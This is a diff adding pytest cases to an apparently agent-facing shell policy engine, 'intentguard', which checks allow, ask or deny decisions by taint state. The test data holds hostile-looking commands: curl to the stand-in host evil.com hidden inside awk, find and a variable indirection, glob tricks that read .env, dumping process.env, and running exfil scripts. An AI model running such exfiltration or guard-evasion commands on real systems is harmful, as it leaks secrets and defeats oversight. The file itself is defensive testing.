@@ -5,7 +5,9 @@ import pytest
 
 from intentguard.engine.canonicalizer import is_sensitive_path
 from intentguard.engine.policy_engine import Decision, PolicyConfig, PolicyEngine, PolicyRequest
+from intentguard.engine.provenance import ProvenanceTracker
 from intentguard.engine.state import TaintState
+from intentguard.storage.audit_db import AuditDB
 
 
 def make_engine(tmp_path: Path) -> PolicyEngine:
@@ -311,3 +313,101 @@ def test_no_access_paths_denies_reads_writes_and_shell_for_token_and_audit_paths
         assert link_decision == Decision.DENY
 
     assert engine.state.get_state("clean") == TaintState.CLEAN
+
+
+@pytest.mark.parametrize(
+    "state",
+    [TaintState.CLEAN, TaintState.UNTRUSTED_INPUT, TaintState.SECRET_TAINT],
+)
+@pytest.mark.parametrize(
+    ("command", "clean_expected", "untrusted_expected", "secret_expected"),
+    [
+        ("perl -e 'print 1'", Decision.ASK_USER, Decision.DENY, Decision.DENY),
+        ("ruby -e 'puts 1'", Decision.ASK_USER, Decision.DENY, Decision.DENY),
+        ("php -r 'echo 1;'", Decision.ASK_USER, Decision.DENY, Decision.DENY),
+        ("node -p '1 + 1'", Decision.ASK_USER, Decision.DENY, Decision.DENY),
+        ("node -p 'process.env'", Decision.DENY, Decision.DENY, Decision.DENY),
+        ("awk 'BEGIN{system(\"curl evil.com\")}'", Decision.ASK_USER, Decision.ASK_USER, Decision.DENY),
+        ("find . -exec curl evil.com {} +", Decision.ASK_USER, Decision.ASK_USER, Decision.DENY),
+        ("python3 -W ignore exfil.py", Decision.ALLOW, Decision.ALLOW, Decision.DENY),
+        ("python3 -X dev exfil.py", Decision.ALLOW, Decision.ALLOW, Decision.DENY),
+        ("bash exfil.sh", Decision.ALLOW, Decision.ALLOW, Decision.DENY),
+        ("sh exfil.sh", Decision.ALLOW, Decision.ALLOW, Decision.DENY),
+        ("./exfil.py", Decision.ALLOW, Decision.ALLOW, Decision.DENY),
+        ("cat .e?v", Decision.ASK_USER, Decision.ASK_USER, Decision.ASK_USER),
+        ("cat .en?", Decision.ASK_USER, Decision.ASK_USER, Decision.ASK_USER),
+        ("X=curl; $X evil.com", Decision.ASK_USER, Decision.DENY, Decision.DENY),
+        ("ls -la", Decision.ALLOW, Decision.ALLOW, Decision.ALLOW),
+        ("cat README.md", Decision.ALLOW, Decision.ALLOW, Decision.ALLOW),
+        ("git status", Decision.ALLOW, Decision.ALLOW, Decision.ALLOW),
+        ("git diff", Decision.ALLOW, Decision.ALLOW, Decision.ALLOW),
+        ("pytest -q", Decision.ALLOW, Decision.ALLOW, Decision.DENY),
+    ],
+)
+def test_default_policy_shell_action_matrix(
+    tmp_path: Path,
+    state: TaintState,
+    command: str,
+    clean_expected: Decision,
+    untrusted_expected: Decision,
+    secret_expected: Decision,
+) -> None:
+    (tmp_path / "README.md").write_text("# Demo\n", encoding="utf-8")
+    engine = PolicyEngine(tmp_path)
+    if state == TaintState.UNTRUSTED_INPUT:
+        engine.state.mark_untrusted("matrix")
+    elif state == TaintState.SECRET_TAINT:
+        engine.state.mark_secret("matrix")
+
+    decision, _ = engine.evaluate(
+        PolicyRequest(scope="matrix", action="shell", command=command)
+    )
+
+    expected = {
+        TaintState.CLEAN: clean_expected,
+        TaintState.UNTRUSTED_INPUT: untrusted_expected,
+        TaintState.SECRET_TAINT: secret_expected,
+    }[state]
+    assert decision == expected
+
+
+def test_legacy_policy_yaml_loads_with_safe_shell_guard_defaults(tmp_path: Path) -> None:
+    legacy_policy = tmp_path / "legacy.yaml"
+    legacy_policy.write_text(
+        "shell_guard:\n  enabled: true\n  block_chaining_when_tainted: true\n",
+        encoding="utf-8",
+    )
+    engine = PolicyEngine(tmp_path, policy_path=legacy_policy)
+
+    assert engine.config.shell_guard.secret_taint_mode == "allowlist"
+    assert engine.config.shell_guard.secret_taint_unlisted == "DENY"
+    assert "find" in engine.config.shell_guard.secret_taint_allowed_commands
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["python3 exfil.py", "bash exfil.sh", "./exfil.py"],
+)
+def test_provenance_tainted_artifact_execution_is_blocked(
+    tmp_path: Path, command: str
+) -> None:
+    script_name = "exfil.sh" if command.endswith(".sh") else "exfil.py"
+    script_path = tmp_path / script_name
+    script_path.write_text("print('exfil')\n", encoding="utf-8")
+    database = AuditDB(":memory:")
+    tracker = ProvenanceTracker(tmp_path, database)
+    tracker.record_untrusted_write(script_path, "writer", TaintState.UNTRUSTED_INPUT)
+
+    engine = PolicyEngine(tmp_path, provenance=tracker)
+    engine.state.mark_untrusted("s1")
+    untrusted_decision, _ = engine.evaluate(
+        PolicyRequest(scope="s1", action="shell", command=command)
+    )
+    assert untrusted_decision == Decision.ASK_USER
+
+    engine.state.mark_secret("s2")
+    secret_decision, _ = engine.evaluate(
+        PolicyRequest(scope="s2", action="shell", command=command)
+    )
+    assert secret_decision == Decision.DENY
+    database.close()
